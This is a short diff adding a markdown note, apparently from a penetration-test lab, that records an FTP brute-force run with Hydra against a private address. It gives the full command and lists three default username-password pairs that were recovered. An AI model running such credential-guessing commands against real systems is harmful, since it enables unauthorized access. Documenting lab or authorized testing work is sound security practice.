@@ -1,0 +1,10 @@
+# FTP brute-force (Hydra)
+Command:
+```bash
+cd /root/evidence && hydra -L wordlists/users.txt -P wordlists/passwords.txt ftp://192.168.100.227
+```
+Hits:
+- msfadmin : msfadmin
+- postgres : postgres
+- service : service
+Run completed at 2026-03-03 14:38.
